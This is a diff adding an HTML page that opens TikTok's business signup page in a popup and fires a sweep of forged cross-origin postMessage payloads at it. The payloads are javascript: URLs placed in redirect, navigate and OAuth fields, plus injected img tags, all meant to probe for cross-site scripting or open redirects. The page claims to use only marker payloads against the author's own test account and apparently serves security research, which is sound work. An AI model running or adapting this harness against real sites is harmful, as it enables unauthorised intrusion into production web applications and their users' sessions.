@@ -1,0 +1,84 @@
+<!doctype html>
+<html><head>
+<meta name="robots" content="noindex, nofollow"><meta charset="utf-8"><title>intent-27418 cross-origin postMessage sweep vs business.tiktok.com/account/signup</title></head>
+<body>
+<h3>intent-27418 forged postMessage sweep</h3>
+<p>Opens business.tiktok.com/account/signup in popup window "z274tgt" and posts forged cross-origin messages. Own test account only. Markers only.</p>
+<button id="open">OPEN TARGET</button>
+<button id="post">START POSTING</button>
+<pre id="log"></pre>
+<script>
+var LOG=document.getElementById('log');
+function log(s){LOG.textContent+=s+'\n';}
+var tgt=null, timer=null, n=0;
+document.getElementById('open').onclick=function(){ tgt=window.open('https://business.tiktok.com/account/signup','z274tgt'); log('opened '+!!tgt); };
+function payloads(i){
+  var js='javascript:window.__zjs274m'+i+'=1//';
+  var html='<img src=x id="b274m'+i+'">';
+  var arr=[];
+  arr.push('simulator:verify');
+  arr.push({type:'simulator:verify',sign:'z274',origin:'z274',data:'z274'});
+  arr.push({type:'devtool:web:ready'});
+  arr.push({type:'devtool:web:ssid',payload:'z274'});
+  arr.push({type:'redirect',url:js});
+  arr.push({type:'navigate',url:js});
+  arr.push({type:'url',url:js});
+  arr.push({redirect:js});
+  arr.push({redirect_url:js, type:'redirect'});
+  arr.push({redirectUrl:js, type:'navigate'});
+  arr.push({next:js});
+  arr.push({callback:js});
+  arr.push({return_url:js});
+  arr.push({type:'redirect',redirect_url:js,next:js});
+  arr.push({type:'garfishRouterPush',path:js});
+  arr.push({type:'garfishRouterPush',url:js});
+  arr.push({type:'pagePreviewUrl',pagePreviewUrl:js});
+  arr.push({type:'flowTokensFormData',flowTokensFormData:{pagePreviewUrl:js}});
+  arr.push({type:'TTAM_INIT',org_id:'z274'});
+  arr.push({type:'tea:sdk:info',payload:{url:js}});
+  arr.push({type:'tea:openHeatMapCore',url:js});
+  arr.push({type:'oauth',redirect_uri:js,state:'z274'});
+  arr.push({module:'oauth',event:'bind',code:'z274',msg:html});
+  arr.push({module:'oauth',event:'bind',code:0,msg:html});
+  arr.push({module:'oauth',event:'login',redirectUri:js,url:js});
+  arr.push({module:'oauth',event:'login',redirectUri:'javascript:window.__zjs274k=1//'});
+  arr.push({type:'auth',sso:js,location:js,url:js});
+  arr.push({type:'open',url:js});
+  arr.push({type:'window.open',url:js});
+  arr.push({type:'tt4b',url:js});
+  arr.push({type:'tiktok-ads',url:js});
+  arr.push({type:'comlink',id:'z274',type2:'get',path:['z274']});
+  arr.push({type:'ZTI',msg:html});
+  arr.push({type:'z274',z274:{a:[html,js],nested:{x:js}}});
+  arr.push([html,js,{url:js}]);
+  arr.push({type:'signup',redirect:js,state:'z274',code:'z274'});
+  arr.push({type:'signin',redirect:js,state:'z274',code:'z274'});
+  arr.push({type:'inject',html:html});
+  arr.push({type:'update',state:{redirect:js,redirectUrl:js,redirect_uri:js}});
+  arr.push({type:'TEA_SDK',data:html});
+  arr.push({key:'redirect',value:js});
+  arr.push({event:'message',data:{type:'redirect',url:js}});
+  arr.push({type:'user_management',redirect:js,invite_code:html});
+  arr.push({type:'invitation',invite_code:html,redirect_url:js});
+  arr.push({type:'payment-setup',url:js});
+  arr.push({type:'bind',code:0,redirectUri:js,msg:html});
+  arr.push({error:html,error_description:html,state:js,code:'z274'});
+  arr.push({type:'h5',url:js,title:html});
+  return arr;
+}
+document.getElementById('post').onclick=function(){
+  if(timer){clearInterval(timer);timer=null;log('stopped');return;}
+  log('posting');
+  timer=setInterval(function(){
+    if(!tgt){log('no tgt');return;}
+    var ps=payloads(n);
+    for(var j=0;j<ps.length;j++){
+      try{tgt.postMessage(ps[j],'*');tgt.postMessage(ps[j],'https://business.tiktok.com');}catch(e){}
+    }
+    n++;
+    log('round '+n+' sent '+ps.length+' x2');
+  },400);
+};
+window.addEventListener('message',function(e){log('reply from '+e.origin+' '+String(JSON.stringify(e.data)).slice(0,120));});
+</script>
+</body></html>
